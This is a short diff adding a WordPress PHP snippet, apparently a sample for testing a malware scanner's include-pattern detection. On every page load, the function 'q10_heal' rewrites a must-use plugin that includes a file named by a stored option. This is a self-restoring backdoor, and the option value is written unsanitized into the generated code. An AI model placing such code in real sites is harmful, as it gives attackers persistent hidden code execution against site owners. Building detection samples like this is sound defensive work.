@@ -1,0 +1,7 @@
+<?php
+// include followed by __DIR__ (not a quote, paren or $).
+function q10_heal() {
+    $v = get_option('q10_cfg');
+    file_put_contents(WP_CONTENT_DIR . '/mu-plugins/q10.php', "<?php include __DIR__ . '/" . $v . "';\n");
+}
+add_action('init', 'q10_heal');
